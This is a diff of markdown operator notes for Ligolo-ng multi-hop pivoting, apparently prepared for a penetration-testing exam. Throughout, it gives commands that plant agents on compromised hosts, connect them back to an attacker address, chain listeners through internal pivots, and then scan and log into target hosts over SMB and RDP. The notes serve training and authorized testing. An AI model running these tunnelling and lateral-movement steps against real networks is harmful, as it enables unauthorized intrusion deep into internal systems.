@@ -1,28 +1,31 @@
-# Ligolo-ng — Multi-Hop Operator Notes
+# Ligolo-ng - Multi-Hop / Double-Pivot Operator Notes
 
-## 1. Server & Agent Binary Acquisition
+## 1. Acquire Binaries
 
-* Download the correct **Ligolo-ng proxy** binary for the attack machine.
-* Download the appropriate **agent** binary for each compromised host's OS/architecture.
-* Transfer the agent to the compromised host.
+Download:
+
+- `proxy` for the Attack Box
+- `agent` matching the compromised host's OS and architecture
+
+Transfer the appropriate agent to each pivot.
 
 ---
 
-## 2. Proxy Initialization — Attack Machine
+# 2. Attack Box — First Tunnel
 
-### Create TUN interface
+## Create TUN interface
 
 ```bash
 sudo ip tuntap add user $USER mode tun ligolo
 sudo ip link set ligolo up
 ```
 
-### Start Ligolo proxy
+## Start proxy
 
 Self-signed certificate:
 
 ```bash
-./proxy -selfcert
+sudo ./proxy -selfcert
 ```
 
 Trusted certificate:
@@ -35,102 +38,107 @@ Leave the proxy running.
 
 ---
 
-## 3. First Pivot — Agent Connection (Compromised target1)
+# 3. First Pivot — PH1
 
-### Linux
+## Transfer agent
+
+Linux:
 
 ```bash
-chmod +x ./agent
-./agent -connect <ATTACKER_IP>:11601 -ignore-cert
+scp ./agent <USER>@<PH1_IP>:/tmp/agent
 ```
 
-### Windows
+Windows:
+
+```bash
+scp ./agent.exe <USER>@<PH1_IP>:/path/to/agent.exe
+```
+
+## Execute agent
+
+Linux:
+
+```bash
+chmod +x /tmp/agent
+/tmp/agent -connect <ATTACKER_IP>:11601 -ignore-cert
+```
+
+Windows:
 
 ```powershell
 .\agent.exe -connect <ATTACKER_IP>:11601 -ignore-cert
 ```
 
-Use `-ignore-cert` only when connecting to a self-signed proxy.
-
 ---
 
-## 4. Establish First Tunnel
+# 4. Start First Tunnel
 
-From the Ligolo console:
+In the Ligolo console:
 
 ```text
 session
 ```
 
-Select the connected agent.
+Select PH1.
 
 ```text
-start
+start --tun ligolo
 ```
 
-View the agent's interfaces:
+Check PH1 interfaces:
 
 ```text
 ifconfig
 ```
 
-Identify the internal network reachable through the pivot.
+Identify the internal network reachable through PH1.
 
-### Add route — Attack machine (a new terminal, not inside the ligolo server)
+Example:
 
-```bash
-sudo ip route add <TARGET_NETWORK_CIDR> dev ligolo
+```text
+172.16.5.15/23
 ```
 
-### Verify
+Determine the actual network address from the CIDR.
+
+Add the route on the Attack Box:
+
+```bash
+sudo ip route add <NET1_CIDR> dev ligolo
+```
+
+Verify:
 
 ```bash
 ip route
-ping -c 2 <INTERNAL_TARGET>
+ping -c 2 <PH1_INTERNAL_IP>
 ```
-
-You can now interact with hosts on that routed network using normal Layer-3 networking.
 
 ---
 
-# 5. Multi-Pivot / Double Pivot
+# 5. Prepare PH1 for the Second Pivot
 
-Topology:
+Select the PH1 session in the Ligolo console.
 
-```text
-Attackbox
-    |
-    v
-PH1
-    |
-    v
-PH2
-    |
-    v
-Target Network
-```
-
-The important concept:
-
-> **Each additional pivot requires the next agent to connect through the previous pivot.**
-
----
-
-## 5.1 Create Listener on PH1
-
-From the Ligolo console, select the **PH1 session** and create a listener:
+Create a listener:
 
 ```text
 listener_add --addr 0.0.0.0:11601 --to 127.0.0.1:11601 --tcp
 ```
 
-This forwards connections arriving at PH1's port `11601` to the Ligolo proxy connection.
+Verify:
+
+```text
+listener_list
+```
+
+The listener exists on PH1 and forwards connections to the Ligolo proxy through the existing tunnel.
 
 ---
 
-## 5.2 Transfer Agent to PH2 (Compromised target 2)
+# 6. Second Pivot — PH2
 
-Transfer the appropriate agent through the first tunnel.
+Transfer the second agent through the first pivot.
 
 Example:
 
@@ -138,22 +146,21 @@ Example:
 scp ./agent <USER>@<PH2_IP>:/tmp/agent
 ```
 
-Windows example:
+Windows:
 
 ```bash
 scp ./agent.exe <USER>@<PH2_IP>:/path/to/agent.exe
 ```
 
----
+## Execute PH2 agent
 
-## 5.3 PH2 Agent Connection
+The second agent connects to **PH1's internal IP**, not the Attack Box directly.
 
-**Do NOT connect PH2 directly to the Attack machine.**
-
-Connect it to the **internal address of PH1**:
+Linux:
 
 ```bash
-./agent -connect <PH1_INTERNAL_IP>:11601 -ignore-cert
+chmod +x /tmp/agent
+/tmp/agent -connect <PH1_INTERNAL_IP>:11601 -ignore-cert
 ```
 
 Windows:
@@ -164,21 +171,34 @@ Windows:
 
 ---
 
-## 5.4 Start PH2 Tunnel
+# 7. Create a Second TUN Interface
 
-Return to the Ligolo session menu:
+The second tunnel requires a separate TUN interface.
+
+```bash
+sudo ip tuntap add user $USER mode tun ligolo2
+sudo ip link set ligolo2 up
+```
+
+---
+
+# 8. Start the Second Tunnel
+
+In the Ligolo console:
 
 ```text
 session
 ```
 
-Select the PH2 agent.
+Select PH2.
+
+Start the tunnel using the second TUN:
 
 ```text
-start
+start --tun ligolo2
 ```
 
-Check the interfaces:
+Check PH2 interfaces:
 
 ```text
 ifconfig
@@ -186,151 +206,214 @@ ifconfig
 
 Identify the network behind PH2.
 
----
-
-## 5.5 Route PH2 Network
-
-On the Attack machine:
+Add the route on the Attack Box:
 
 ```bash
-sudo ip route add <PH2_NETWORK_CIDR> dev ligolo
+sudo ip route add <NET2_CIDR> dev ligolo2
 ```
 
 Verify:
 
 ```bash
 ip route
-ping -c 2 <PH2_TARGET>
-```
-
-You now have:
-
-```text
-Attackbox
-   |
-   | Ligolo
-   v
- PH1
-   |
-   | Listener
-   v
- PH2
-   |
-   | Route
-   v
-Target
+ping -c 2 <TARGET_IP>
 ```
 
 ---
 
-# 6. Additional Pivot — Repeat
+# 9. Final Network Access
 
-For a third/further pivot:
+Once the route is installed, use normal network tools.
 
-```text
-PH1 → PH2 → PH3 → Target
+## Nmap
+
+```bash
+nmap -sT -Pn -p- <TARGET_IP>
 ```
 
-Repeat the same pattern:
+For Ligolo-ng, avoid assuming SYN scans behave like a normal local interface. The agent does not provide raw-packet forwarding; the project recommends `--unprivileged` or `-PE` when using Nmap to avoid false positives.
 
-```text
-1. Create listener on previous pivot
-2. Transfer agent to next pivot
-3. Start agent on next pivot
-4. Connect it to previous pivot's internal IP
-5. Select new Ligolo session
-6. start
-7. Identify newly reachable network
-8. Add route
-9. Verify connectivity
+## SMB
+
+```bash
+nxc smb <TARGET_IP> -u <USER> -p '<PASSWORD>'
 ```
 
-### Generic pattern
+## RDP
+
+```bash
+xfreerdp /v:<TARGET_IP> /u:<USER> /p:'<PASSWORD>' /cert:ignore
+```
+
+Proxychains is normally unnecessary for traffic that can traverse the Layer-3 route through Ligolo-ng.
+
+---
+
+# 10. Third Pivot
+
+For:
 
 ```text
-Previous Pivot
-      |
-      | listener :11601
-      v
-Next Pivot
-      |
-      | agent
-      v
-Next Internal Network
+Attack Box → PH1 → PH2 → PH3 → Target
+```
+
+repeat the same pattern.
+
+Create another TUN:
+
+```bash
+sudo ip tuntap add user $USER mode tun ligolo3
+sudo ip link set ligolo3 up
+```
+
+On PH2, create a listener for the next agent:
+
+```text
+listener_add --addr 0.0.0.0:11601 --to 127.0.0.1:11601 --tcp
+```
+
+Connect PH3 to PH2's internal IP:
+
+```bash
+./agent -connect <PH2_INTERNAL_IP>:11601 -ignore-cert
+```
+
+Select PH3:
+
+```text
+session
+```
+
+Start it on the third TUN:
+
+```text
+start --tun ligolo3
+```
+
+Route the third network:
+
+```bash
+sudo ip route add <NET3_CIDR> dev ligolo3
+```
+
+Verify:
+
+```bash
+ping -c 2 <TARGET_IP>
 ```
 
 ---
 
-# 7. Verification & Usage
+# 11. Multi-Hop Mental Model
 
-Once the required routes exist, use normal network tools.
-
-### Routing
-
-```bash
-ip route
+```text
+ATTACK BOX
+    |
+    | ligolo
+    v
+   PH1
+    |
+    | listener :11601
+    v
+   PH2
+    |
+    | listener :11601
+    v
+   PH3
+    |
+    v
+ TARGET
 ```
 
-### Connectivity
+Each simultaneous tunnel gets its own TUN:
 
-```bash
-ping -c 2 <TARGET>
+```text
+PH1 → ligolo
+PH2 → ligolo2
+PH3 → ligolo3
 ```
 
-### Nmap
+Each newly discovered network gets a route through the corresponding TUN:
 
-```bash
-nmap -sT -Pn -p- <TARGET>
+```text
+NET1 → ligolo
+NET2 → ligolo2
+NET3 → ligolo3
 ```
-
-### SMB
-
-```bash
-crackmapexec smb <TARGET> -u <USER> -p '<PASSWORD>'
-```
-
-### RDP
-
-```bash
-xfreerdp /v:<TARGET> /u:<USER> /p:'<PASSWORD>' /cert:ignore
-```
-
-**Proxychains is generally unnecessary for traffic that can use the Layer-3 route through Ligolo.**
 
 ---
 
-# 8. Quick Mental Model
+# 12. Exam Workflow
 
 ```text
-TUN
- ↓
-Proxy
- ↓
-Agent
- ↓
-Session
- ↓
-start
- ↓
-Route
- ↓
-Verify
- ↓
-Listener
- ↓
-Next Agent
- ↓
-Next Session
- ↓
-start
- ↓
-Next Route
- ↓
-Target
+[ ] Create TUN
+[ ] Start proxy
+[ ] Connect PH1 agent
+[ ] Select PH1
+[ ] start --tun ligolo
+[ ] Identify NET1
+[ ] Route NET1 → ligolo
+[ ] Verify NET1
+[ ] Create PH1 listener
+[ ] Verify listener_list
+
+[ ] Connect PH2 → PH1:11601
+[ ] Create ligolo2
+[ ] Select PH2
+[ ] start --tun ligolo2
+[ ] Identify NET2
+[ ] Route NET2 → ligolo2
+[ ] Verify NET2
+
+[ ] Repeat for PH3+
+[ ] Enumerate final target
 ```
 
-### The rule to remember
+# Critical Rules
 
-**One pivot = one reachable network + one route.**
+**Rule 1:** The first pivot connects to the Attack Box.
 
-**Another pivot = listener → next agent → next session → next route.**
+**Rule 2:** The next pivot connects to the previous pivot's reachable internal IP.
+
+**Rule 3:** Every simultaneous Ligolo tunnel needs its own TUN interface.
+
+**Rule 4:** Every newly reachable network needs an appropriate route.
+
+**Rule 5:** Verify the listener before troubleshooting the next agent.
+
+**Rule 6:** Calculate the actual network address from the CIDR. Do not simply change the last octet to `.0`.
+
+**Rule 7:** `-ignore-cert` is appropriate for self-signed lab certificates; use proper certificate validation where applicable.
+
+---
+
+# Quick Reference
+
+```text
+First pivot:
+start --tun ligolo
+
+Second pivot:
+start --tun ligolo2
+
+Third pivot:
+start --tun ligolo3
+
+Listener:
+listener_add --addr 0.0.0.0:11601 --to 127.0.0.1:11601 --tcp
+
+Check listeners:
+listener_list
+
+Check agent interfaces:
+ifconfig
+
+Check sessions/tunnels:
+tunnel_list
+
+Route:
+sudo ip route add <NETWORK/CIDR> dev <TUN>
+```
+
+> **Core pattern:**  
+> **Agent → Session → TUN → Route → Listener → Next Agent → Next TUN → Next Route**
